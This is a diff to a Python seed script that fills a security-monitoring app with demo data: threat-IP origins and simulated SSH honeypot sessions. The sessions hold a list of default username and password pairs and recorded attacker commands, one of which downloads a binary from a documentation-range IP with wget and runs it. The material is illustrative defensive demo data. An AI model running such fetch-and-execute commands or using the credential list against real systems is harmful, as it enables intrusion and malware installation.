@@ -194,8 +194,8 @@ def seed(data_dir: Path) -> None:
     from .crypto import get_vault, hash_password
     from .db import init_engine, session_scope
     from .engine import _summary_facts
-    from .models import (AIIncident, AIPendingAction, AuditLog, DiscoveredDevice, Finding, HealthSample, Host, Job,
-                         NotificationChannel, Scan, Setting, User, Vulnerability, utcnow)
+    from .models import (AIIncident, AIPendingAction, AuditLog, DiscoveredDevice, Finding, HealthSample, HoneypotSession, Host, Job,
+                         NotificationChannel, Scan, Setting, ThreatIP, User, Vulnerability, utcnow)
     from .notify import encrypt_config
     from .scanner import checks as checks_mod
     from .scanner.scoring import category_scores, grade, health_status, score
@@ -257,6 +257,27 @@ def seed(data_dir: Path) -> None:
                 evs.append(shield.LogEvent(ts, ip, kind, samples[kind].format(ip=ip), extra={"count": 37} if kind == "web_404" else {}))
             res = shield.ingest(db, h, evs, settings, now)
             shield.evaluate(db, settings, res.touched, now)
+    # ---- origins (demo addresses are documentation ranges, so origins are illustrative) and SSH honeypot ----
+    nets = [("CN", 4134, "CHINANET-BACKBONE"), ("NL", 48721, "BULLETPROOF-HOSTING-EXAMPLE"), ("RU", 210644, "EXAMPLE-DEDICATED"),
+            ("US", 398705, "SCANNER-RESEARCH-EXAMPLE"), ("DE", 60729, "TOR-EXIT-EXAMPLE"), ("RO", 47890, "UNMANAGED-SERVERS-EXAMPLE"),
+            ("VN", 137951, "EXAMPLE-CLOUD-VN"), ("BR", 28202, "EXAMPLE-TELECOM-BR"), ("SG", 132203, "EXAMPLE-CLOUD-SG"),
+            ("IN", 9829, "EXAMPLE-BROADBAND-IN")]
+    with session_scope() as db:
+        for i, t in enumerate(db.query(ThreatIP).order_by(ThreatIP.id).all()):
+            cc, asn, name = nets[[0, 0, 1, 0, 2, 3, 1, 4, 0, 5, 6, 2, 7, 8, 0, 9, 1, 3, 2, 0, 6, 5, 8, 4, 9, 7][i % 26]]
+            t.country, t.asn, t.as_name = cc, asn, name
+            t.rep_verdict = ["malicious", "", "suspicious", "malicious", ""][i % 5]
+        creds = [("root", "123456"), ("admin", "admin"), ("root", "Huawei@123"), ("ubuntu", "ubuntu"), ("oracle", "oracle123"),
+                 ("pi", "raspberry"), ("root", "P@ssw0rd"), ("test", "test"), ("postgres", "postgres"), ("root", "1qaz2wsx")]
+        for i in range(14):
+            ip = attackers[i % len(attackers)]
+            got_in = i % 4 == 0
+            db.add(HoneypotSession(ip=ip, port=2222, started_at=now - timedelta(minutes=37 * i + 5), ended_at=now - timedelta(minutes=37 * i + 4),
+                                   client=["SSH-2.0-Go", "SSH-2.0-libssh_0.9.6", "SSH-2.0-PuTTY_Release_0.78"][i % 3],
+                                   attempts=[list(creds[(i + k) % len(creds)]) for k in range(1 + i % 3)], logged_in=got_in,
+                                   commands=["uname -a; nproc; cat /proc/cpuinfo | grep name | wc -l",
+                                             "cd /tmp; wget http://192.0.2.66/bins/x86.bin; chmod +x x86.bin; ./x86.bin ssh.x86"] if got_in else [],
+                                   urls=["http://192.0.2.66/bins/x86.bin"] if got_in else []))
     # ---- scans, findings, vulnerabilities ----
     for s in specs:
         hid = ids[s["name"]]
